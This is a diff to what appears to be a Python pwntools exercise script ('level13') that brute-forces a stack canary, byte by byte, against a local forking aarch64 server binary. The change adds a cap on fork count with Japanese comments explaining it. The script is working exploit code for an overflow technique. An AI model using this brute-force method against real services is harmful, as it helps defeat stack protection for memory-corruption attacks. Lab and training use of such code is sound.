@@ -4,6 +4,16 @@ from .common import *  # noqa: F401,F403
 
 from . import marker as stage_marker
 
+# 1 回の送信で 1 回 fork する題材なので、送信回数がそのまま fork 数になる。上限を
+# 置かないと、サーバ側が子を reap しないビルドに変わったときに pid を使い切り、
+# 「canary を確定できなかった」という原因と無関係な失敗になる（x64 は MAX_FORKS=4000）。
+MAX_FORKS = 4000
+
+
+class ForkLimit(Exception):
+    """fork の上限を超えた（サーバが子を reap していない疑い）。"""
+
+
 def run_level13() -> bool:
     """fork サーバの canary 総当たり。
 
@@ -14,8 +24,13 @@ def run_level13() -> bool:
     サーバは「長さ 2 バイト + 本体」のバイナリ入力なので NUL も送れる。
     """
     io = process("./hello_aarch64_fork")
+    forks = 0
 
     def send(payload: bytes) -> bytes:
+        nonlocal forks
+        forks += 1
+        if forks > MAX_FORKS:
+            raise ForkLimit(f"fork が {MAX_FORKS} 回を超えた（サーバが子を reap していない？）")
         io.send(len(payload).to_bytes(2, "little") + payload)
         while True:                       # 子の "child ok" は判定に使えない
             line = io.recvline(timeout=3)
@@ -29,7 +44,13 @@ def run_level13() -> bool:
     for _ in range(7):
         hit = None
         for guess in range(256):
-            if send(b"A" * 64 + known + bytes([guess])) == b"child exit 0":
+            try:
+                ans = send(b"A" * 64 + known + bytes([guess]))
+            except ForkLimit as e:
+                log.failure(str(e))
+                io.close()
+                return False
+            if ans == b"child exit 0":
                 hit = guess
                 tries.append(guess + 1)
                 break
